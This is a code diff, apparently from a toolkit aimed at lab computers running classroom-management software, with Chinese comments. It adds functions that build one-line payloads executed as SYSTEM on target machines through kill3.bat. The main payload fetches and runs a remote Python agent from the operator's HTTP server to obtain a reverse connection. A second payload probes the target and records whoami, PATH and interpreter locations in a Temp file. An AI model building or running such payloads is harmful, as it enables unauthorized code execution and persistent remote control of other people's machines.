@@ -344,7 +344,7 @@ PY_AUTO_ORDER = ("py -3", "python3", "python")
 
 
 def build_py_cmd3(http_host, http_port, interp="auto", path="/agent.py",
-                  ps_path=None):
+                  ps_path=None, exe=""):
     """构造在目标机拉起 Python 版 Agent 的 cmd3（单行，适配 kill3.bat）。
 
     interp=auto 时按 PY_AUTO_ORDER 依次尝试，命中即执行（cmd 的 || 只在
@@ -353,13 +353,23 @@ def build_py_cmd3(http_host, http_port, interp="auto", path="/agent.py",
     ps_path 给定时追加一条 PowerShell 兜底命令：Python 脚本用 py2 执行会在
     import urllib.request 处直接失败，整条链走完仍然没人执行时，至少还能用
     PowerShell 版连上，而不是「投放成功但永远等不到反连」。
+
+    exe 给定（目标机 python 的绝对路径）时只用这一条带引号的命令：
+    kill3.bat 是 SYSTEM 身份执行的，SYSTEM 的 PATH 通常是「系统 PATH」，
+    而机房里 python 多半装在某个用户的 %LOCALAPPDATA%\Programs\Python 下，
+    只进了那个用户的 PATH —— 于是交互式 cmd 里 python 好好的，SYSTEM 里
+    却根本解析不到这个名字。绝对路径绕开整个 PATH 问题。
     """
     url = "http://%s:%d%s" % (http_host, int(http_port), path)
     code = _py_code(url)
-    if interp and interp != "auto":
+    exe = (exe or "").strip()
+    if exe:
+        # 路径可能带空格，引号必须包住整个可执行文件路径
+        chain = ['"%s" -c "%s"' % (exe.strip('"'), code)]
+    elif interp and interp != "auto":
         chain = ['%s -c "%s"' % (interp, code)]
     else:
-        chain = ['%s -c "%s"' % (exe, code) for exe in PY_AUTO_ORDER]
+        chain = ['%s -c "%s"' % (name, code) for name in PY_AUTO_ORDER]
     if ps_path:
         # 复用 PowerShell 版的构造函数，命令行写法只有一处定义
         from oseasy_toolkit.features.agent.templates import build_agent_cmd3
@@ -371,3 +381,27 @@ def build_py_launcher(http_host, http_port, path="/agent.py"):
     """便于排查的等价命令行（与 cmd3 一致，不带 shell 兜底）。"""
     return '%s -c "%s"' % ("python", _py_code("http://%s:%d%s"
                                              % (http_host, int(http_port), path)))
+
+
+#: 探测结果落盘位置（SYSTEM 可写；用户到目标机打开这个文件即可）
+PY_PROBE_MARKER = "C:\\Windows\\Temp\\oe_pyprobe.txt"
+
+
+def build_py_probe_cmd3(marker=PY_PROBE_MARKER):
+    """构造「探测目标机 Python」的 cmd3：把 SYSTEM 视角的事实写进一个文本文件。
+
+    为什么需要它：交互式 cmd 里 `python` 能用，不代表 SYSTEM 能用——
+    kill3.bat 以 SYSTEM 执行，用的是系统 PATH 与 SYSTEM 的用户目录。
+    这里一次性记下 whoami / PATH 解析结果 / 各常见安装目录，
+    用户打开 marker 文件就能判断到底是「没装」「只在用户 PATH」还是「Store 别名」。
+
+    单行、只用 cmd 内建命令，整条 payload 约 277 字节，远小于 9030 的 1023。
+    """
+    mark = str(marker or PY_PROBE_MARKER)
+    # 重定向放在括号外面：语义无歧义，也不需要 ^ 转义（括号内的 2^>^&1
+    # 只有在给组内单条命令单独重定向时才需要，写错就整行语法错）
+    return ('set "F=' + mark + '" & (whoami & where python & where py'
+            ' & python -V & py -3 -V'
+            ' & dir /b "%ProgramFiles%\\Python*" "%ProgramFiles(x86)%\\Python*"'
+            ' "C:\\Python*" "%LOCALAPPDATA%\\Programs\\Python"'
+            ') > "%F%" 2>&1')
